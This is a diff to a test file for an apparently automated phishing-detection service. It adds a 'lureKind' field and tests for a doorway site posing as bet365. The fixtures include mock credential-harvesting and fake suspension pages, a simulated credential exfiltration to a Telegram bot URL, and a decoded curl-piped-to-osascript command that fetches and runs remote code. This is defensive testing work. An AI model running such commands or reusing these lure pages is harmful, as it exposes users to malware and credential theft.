@@ -23,6 +23,7 @@ import { eq } from "drizzle-orm";
 import { sha256Hex } from "../../util/hash";
 import { waitForStatus, websiteSubmission } from "../test_helpers";
 import { runQueuedVisits } from "../visit_queue/test_helpers";
+import { UNPROVEN_LURE_CLAIM } from "../visit/lures";
 
 useTemporaryDatabase();
 
@@ -90,14 +91,14 @@ type ClassifierAnswers = Record<string, Record<string, unknown>>;
 
 /** What the classifier answers for each page of the kit. */
 const KIT_ANSWERS: ClassifierAnswers = {
-	[CONSENT]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], hiddenFrameRef: "", mobileHandoff: false },
-	[GET_STARTED]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], hiddenFrameRef: "", mobileHandoff: false },
+	[CONSENT]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false },
+	[GET_STARTED]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false },
 	[RECOVERY]: {
 		finding: "phishing",
 		phishingBasis: "credential_theft",
 		evidenceQuote: "Access your wallet with your Secret Recovery Phrase",
 		collectionFieldRefs: ["f2", "f3"],
-		hiddenFrameRef: "", mobileHandoff: false,
+		lureKind: "none", hiddenFrameRef: "", mobileHandoff: false,
 	},
 };
 
@@ -189,8 +190,8 @@ PAGES[SIGN_IN] = `<html lang="en"><head><title>Sign in to your account</title></
 </div></body></html>`;
 
 const GATE_ANSWERS: ClassifierAnswers = {
-	[GATE]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], hiddenFrameRef: "", mobileHandoff: false },
-	[SIGN_IN]: { finding: "phishing", phishingBasis: "credential_theft", evidenceQuote: "Enter password", collectionFieldRefs: ["f1"], hiddenFrameRef: "", mobileHandoff: false, impersonatedBrand: "Microsoft", brandOfficialUrl: "https://www.microsoft.com" },
+	[GATE]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false },
+	[SIGN_IN]: { finding: "phishing", phishingBasis: "credential_theft", evidenceQuote: "Enter password", collectionFieldRefs: ["f1"], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false, impersonatedBrand: "Microsoft", brandOfficialUrl: "https://www.microsoft.com" },
 };
 
 
@@ -501,8 +502,8 @@ describe("a visit through a multi-page kit", () => {
 		PAGES[KIT] = `<html><head><title>Sign in</title></head><body><img alt="Microsoft"><h1>Sign in</h1>
 <form method="POST"><input type="email" name="login" placeholder="Email"><input type="password" name="passwd" placeholder="Password"><button>Sign in</button></form></body></html>`;
 		const answers: ClassifierAnswers = {
-			[SESSION_GATE]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], hiddenFrameRef: "", mobileHandoff: false },
-			[KIT]: { finding: "phishing", phishingBasis: "credential_theft", evidenceQuote: "Sign in", collectionFieldRefs: ["f1", "f2"], hiddenFrameRef: "", mobileHandoff: false },
+			[SESSION_GATE]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false },
+			[KIT]: { finding: "phishing", phishingBasis: "credential_theft", evidenceQuote: "Sign in", collectionFieldRefs: ["f1", "f2"], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false },
 		};
 		const captures: SiteVisitOptions[] = [];
 		const visit = visited({ ...liveCapture(SESSION_GATE, hopsTo(SESSION_GATE, { url: SHORT, status: 302 })), requestedUrl: SHORT, ...RESIDENTIAL }, {
@@ -586,8 +587,8 @@ describe("the raw answers of a chain across the pages of a visit", () => {
 		const samePage = liveCapture(CONSENT);
 		const changedPage = liveCapture(GET_STARTED);
 		const answers: ClassifierAnswers = {
-			[CONSENT]: { finding: "benign", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], hiddenFrameRef: "", mobileHandoff: false },
-			[GET_STARTED]: { finding: "benign", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], hiddenFrameRef: "", mobileHandoff: false },
+			[CONSENT]: { finding: "benign", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false },
+			[GET_STARTED]: { finding: "benign", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false },
 		};
 
 		await analyzeWebsite({ submissionId: id, url: CONSENT }, dependencies({
@@ -623,7 +624,7 @@ describe("the raw answers of a chain across the pages of a visit", () => {
 		const prompts: Array<{ kind: "classification" | "analysis"; url: string; prompt: string }> = [];
 		const id = await websiteSubmission(386642078861365249n, TARGET);
 		const answers: ClassifierAnswers = {
-			[TARGET]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], hiddenFrameRef: "", mobileHandoff: false },
+			[TARGET]: { finding: "insufficient_evidence", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false },
 		};
 
 		await analyzeWebsite({ submissionId: id, url: TARGET }, dependencies({
@@ -664,7 +665,7 @@ describe("a page whose Copy button hands out another command than it shows", () 
 		const decoded = "curl -sfL --retry 3 --retry-all-errors https://hostsync.pro/hgp03m/LNcf8Kpm6qWr | osascript -l JavaScript";
 		PAGES[LEVO] = `<html lang="en"><head><title>Levo</title></head><body><h1>Levo</h1><p>The menu bar app for your day.</p>
 <div role="dialog"><h2>Install Levo</h2><p>Run this in Terminal:</p><code>brew install --cask levo</code> <button>Copy</button></div></body></html>`;
-		const answers: ClassifierAnswers = { [LEVO]: { finding: "malware", phishingBasis: "none", evidenceQuote: decoded, collectionFieldRefs: [], hiddenFrameRef: "", mobileHandoff: false } };
+		const answers: ClassifierAnswers = { [LEVO]: { finding: "malware", phishingBasis: "none", evidenceQuote: decoded, collectionFieldRefs: [], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false } };
 		const visit = visited(liveCapture(LEVO), { clipboardWrites: [{ text: copied, documentUrl: LEVO, via: "writeText" }] });
 		const id = await websiteSubmission(384401854580134038n, LEVO);
 
@@ -691,5 +692,146 @@ describe("a page whose Copy button hands out another command than it shows", () 
 		const read = async (name: string) => Buffer.from((await ArtifactsEntity.get(files.find((file) => file.name === name)!.id))!.blob).toString("utf8");
 		expect(JSON.parse(await read("visit-record.json")).clipboardWrites).toEqual([expect.objectContaining({ text: copied, documentUrl: LEVO })]);
 		expect(await read("visit-protocol.txt")).toContain(`Page ${LEVO} put on the clipboard (writeText): ${JSON.stringify(copied)}`);
+	});
+});
+
+/**
+ * ec-bet365.com (case 386867257256450282), one of a family of doorways posing
+ * as a casino's official site: every "Iniciar sesión", "Registrarse" and bonus
+ * button leads to its own /go, which forwards through a tracker; its only
+ * fields are a review form's. Taken for bet365 credential theft on the strength
+ * of its "Iniciar sesión" link, it was reported on 2026-12-03, though the
+ * visit's click on "Registrarse" reached a blank tracker page.
+ */
+describe("a page that poses as a brand and only links to signing up elsewhere", () => {
+	const DOORWAY_SITE = "https://ec-bet365.com";
+	const DOORWAY = `${DOORWAY_SITE}/`;
+	const GO = `${DOORWAY_SITE}/go/`;
+	const TRACKER = "https://goplayredirect.online/dea452b79e2c?var1=c-bt365cm";
+	const KIT_SIGN_IN = "https://bet365-acceso.example.net/login";
+	const OWN_SIGN_IN = `${DOORWAY_SITE}/login/`;
+	const NOTICE = "https://bet365-verificacion.example.net/";
+	PAGES[DOORWAY] = `<html lang="es"><head><title>Bet365 Casino Ecuador: bonos, juegos y pagos USD seguros</title><link rel="canonical" href="https://hombredoliente.org/"></head><body>
+<header><a href="/go"><img src="/img/logo.svg" alt="Bet365"></a><a href="/go">Iniciar sesión</a><a href="/go">Registrarse</a></header>
+<main><h1>Bet365</h1><p>En el sitio web oficial de Bet365, los usuarios ecuatorianos pueden acceder a casino, mesas en vivo, bingo, póker y apuestas deportivas con una sola cuenta.</p>
+<a href="/go/">Obtener bono</a>
+<form class="review-form"><input type="text" name="name" placeholder="Tu nombre" required><textarea name="review" placeholder="Tus comentarios"></textarea><input type="radio" name="rating" value="5"><button>Enviar</button></form></main>
+<footer><a href="/terms-and-conditions/">Términos y condiciones</a> © 2026 Bet365 | Todos los derechos reservados</footer></body></html>`;
+	PAGES[TRACKER] = "<html><head></head><body></body></html>";
+	for (const signIn of [KIT_SIGN_IN, OWN_SIGN_IN]) {
+		PAGES[signIn] = `<html lang="es"><head><title>bet365 - Iniciar sesión</title></head><body><img alt="bet365"><h1>Iniciar sesión</h1>
+<form method="POST"><input type="text" name="usuario" placeholder="Usuario"><input type="password" name="clave" placeholder="Contraseña"><button>Iniciar sesión</button></form></body></html>`;
+	}
+	PAGES[NOTICE] = `<html lang="es"><head><title>bet365</title></head><body><img alt="bet365"><h1>Tu cuenta ha sido suspendida</h1>
+<p>Detectamos actividad inusual. Verifica tu identidad en las próximas 24 horas para no perder tu saldo.</p><a href="https://bet365-verificacion.example.net/verificar">Verificar ahora</a></body></html>`;
+
+	const LURE = { finding: "phishing", phishingBasis: "credential_theft", evidenceQuote: "Iniciar sesión", collectionFieldRefs: [], lureKind: "navigation", hiddenFrameRef: "", mobileHandoff: false, impersonatedBrand: "bet365", brandOfficialUrl: "https://www.bet365.com/" };
+	const SIGN_IN_FORM = { ...LURE, collectionFieldRefs: ["f1", "f2"], lureKind: "none" };
+	const BLANK = { finding: "benign", phishingBasis: "none", evidenceQuote: "", collectionFieldRefs: [], lureKind: "none", hiddenFrameRef: "", mobileHandoff: false };
+	const ANSWERS: ClassifierAnswers = { [DOORWAY]: LURE, [TRACKER]: BLANK, [KIT_SIGN_IN]: SIGN_IN_FORM, [OWN_SIGN_IN]: SIGN_IN_FORM };
+	/** The visit's click on "Registrarse": the doorway's /go, its redirect page, and where that forwarded. */
+	const registerTo = (url: string): WebsiteNavigationHop[] => [
+		{ index: 0, url: `${DOORWAY_SITE}/go`, hostname: "ec-bet365.com", status: 308, redirectTo: GO, contentCaptured: false },
+		{ index: 1, url: GO, hostname: "ec-bet365.com", status: 200, redirectTo: url, contentCaptured: false },
+		{ index: 2, url, hostname: new URL(url).hostname, status: 200, contentType: "text/html", contentCaptured: true },
+	];
+	const report = (stoppedReason: string, blockedByChallenge = false) => ({ report: { asksForPhone: false, blockedByChallenge, stoppedReason } });
+	const assessments = async (id: bigint) => websiteData(await SubmissionsEntity.get(id))!.routes![0]!.siteAssessments!.map(({ hopIndex, finding, judgedHopIndex, rejectedClaim }): Record<string, unknown> => ({ hopIndex, finding, judgedHopIndex, ...(rejectedClaim ? { rejectedClaim } : {}) }));
+	const reportedHosts = async (id: bigint) => (await Promise.all((await AbuseRepository.listReportsForSubmission(id)).map((report) => AbuseRepository.listTargets(report.id)))).flat().map(({ normalizedTarget }) => normalizedTarget).sort();
+	const analyze = async (id: bigint, url: string, walk: ScriptedVisit, extra: { answers?: ClassifierAnswers; modelPrompts?: Array<{ kind: "classification" | "analysis"; url: string; prompt: string }> } = {}) => {
+		const modelCalls: Array<{ kind: "classification" | "analysis"; url: string }> = [];
+		await analyzeWebsite({ submissionId: id, url }, dependencies({
+			answers: extra.answers ?? ANSWERS,
+			captures: [],
+			modelCalls,
+			...(extra.modelPrompts ? { modelPrompts: extra.modelPrompts } : {}),
+			// Each walk, the iPhone's after a desktop's that found nothing too, plays the same visit.
+			capture: () => visited({ ...liveCapture(url), ...RESIDENTIAL }, walk).archive,
+		}));
+		return modelCalls;
+	};
+
+	test("is not phishing when the page its sign-up link reached collected nothing: no report, and the case says why", async () => {
+		const id = await websiteSubmission(386867257256450282n, DOORWAY);
+		const prompts: Array<{ kind: "classification" | "analysis"; url: string; prompt: string }> = [];
+		await analyze(id, DOORWAY, {
+			steps: [{ ...liveCapture(DOORWAY, registerTo(TRACKER)), ...RESIDENTIAL }],
+			agent: report("The registration link redirected to goplayredirect.online, which remained a blank page with no interactive content or fields after waiting."),
+		}, { modelPrompts: prompts });
+
+		const submission = await SubmissionsEntity.get(id);
+		expect(submission?.status).toBe("invalid");
+		expect(await AbuseRepository.listReportsForSubmission(id)).toEqual([]);
+		// Nothing reportable on a desktop: the iPhone walked it again (hops 4 to 7), found the same, and its verdicts are the case's.
+		expect(await assessments(id)).toEqual([0, 4].flatMap((walk) => [
+			...[0, 1, 2].map((hop) => ({ hopIndex: walk + hop, finding: "insufficient_evidence", judgedHopIndex: 4, rejectedClaim: UNPROVEN_LURE_CLAIM })),
+			{ hopIndex: walk + 3, finding: "benign", judgedHopIndex: 7 },
+		]));
+		// The classifier saw where the doorway's buttons go.
+		const doorwayPrompt = prompts.find(({ kind, url }) => kind === "classification" && url === DOORWAY)!.prompt;
+		expect(doorwayPrompt).toContain('outbound_links[3]{url,text,same_site}:\\n  \\"https://ec-bet365.com/go\\",Iniciar sesión,true\\n  \\"https://ec-bet365.com/go/\\",Obtener bono,true\\n');
+	});
+
+	test("is reported with the kit when its sign-up link reached a page of another site that collects the sign-in", async () => {
+		const id = await websiteSubmission(386867257256450283n, DOORWAY);
+		await analyze(id, DOORWAY, {
+			steps: [{ ...liveCapture(DOORWAY, registerTo(KIT_SIGN_IN)), ...RESIDENTIAL }],
+			agent: report("The sign-in page showed an error after the password."),
+		});
+
+		expect((await SubmissionsEntity.get(id))?.status).toBe("reported");
+		expect(await assessments(id)).toEqual([
+			...[0, 1, 2].map((hopIndex) => ({ hopIndex, finding: "phishing", judgedHopIndex: 0 })),
+			{ hopIndex: 3, finding: "phishing", judgedHopIndex: 3 },
+		]);
+		expect(await reportedHosts(id)).toEqual(["bet365-acceso.example.net", "ec-bet365.com"]);
+	});
+
+	test("a later page of its own site that collects the sign-in becomes the site's verdict", async () => {
+		const id = await websiteSubmission(386867257256450284n, DOORWAY);
+		const modelCalls = await analyze(id, DOORWAY, {
+			steps: [{ ...liveCapture(DOORWAY, registerTo(OWN_SIGN_IN)), ...RESIDENTIAL }],
+			agent: report("The sign-in page showed an error after the password."),
+		});
+
+		// The lure did not end the judging of its site: its sign-in page was classified too, and is what is reported.
+		expect(modelCalls.filter(({ kind }) => kind === "classification").map(({ url }) => url)).toEqual([DOORWAY, OWN_SIGN_IN]);
+		expect((await SubmissionsEntity.get(id))?.status).toBe("reported");
+		expect(await assessments(id)).toEqual([0, 1, 2, 3].map((hopIndex) => ({ hopIndex, finding: "phishing", judgedHopIndex: 3 })));
+		expect(websiteData(await SubmissionsEntity.get(id))?.routes?.[0]?.analyzedHopIndex).toBe(3);
+		expect(await reportedHosts(id)).toEqual(["ec-bet365.com"]);
+	});
+
+	test("a later page of its own site that shows nothing reportable leaves the lure's verdict, which the walk then did not prove", async () => {
+		const id = await websiteSubmission(386867257256450285n, DOORWAY);
+		await analyze(id, DOORWAY, {
+			steps: [{ ...liveCapture(DOORWAY, registerTo(OWN_SIGN_IN)), ...RESIDENTIAL }],
+			agent: report("The page showed nothing to fill in."),
+		}, { answers: { ...ANSWERS, [OWN_SIGN_IN]: BLANK } });
+
+		expect((await SubmissionsEntity.get(id))?.status).toBe("invalid");
+		// The iPhone's walk (hops 4 to 7) found the same; its verdict is the case's.
+		expect(await assessments(id)).toEqual([0, 1, 2, 3, 4, 5, 6, 7].map((hopIndex) => ({ hopIndex, finding: "insufficient_evidence", judgedHopIndex: 4, rejectedClaim: UNPROVEN_LURE_CLAIM })));
+	});
+
+	test("is reported when the visit saw its own page send the made-up sign-in off", async () => {
+		const id = await websiteSubmission(386867257256450286n, DOORWAY);
+		await analyze(id, DOORWAY, {
+			requests: (canaries) => [{ timestamp: "2026-11-15T10:00:00.500Z", url: "https://api.telegram.org/bot8123456789:AAH-kit-token/sendMessage", method: "POST", postData: `user=${encodeURIComponent(canaries.email)}` }],
+			agent: report("The page sent the entered values and showed an error."),
+		});
+
+		expect((await SubmissionsEntity.get(id))?.status).toBe("reported");
+		expect((await assessments(id))[0]).toEqual({ hopIndex: 0, finding: "phishing", judgedHopIndex: 0 });
+		expect(await reportedHosts(id)).toEqual(["ec-bet365.com"]);
+	});
+
+	test("a false account-suspension notice stands on its own, even when the visit could not get past it", async () => {
+		const id = await websiteSubmission(386867257256450287n, NOTICE);
+		const notice = { ...LURE, evidenceQuote: "Tu cuenta ha sido suspendida", lureKind: "deceptive_notice" };
+		await analyze(id, NOTICE, { agent: report("A verification challenge blocked the next page.", true) }, { answers: { [NOTICE]: notice } });
+
+		expect((await SubmissionsEntity.get(id))?.status).toBe("reported");
+		expect((await assessments(id))[0]).toEqual({ hopIndex: 0, finding: "phishing", judgedHopIndex: 0 });
 	});
 });
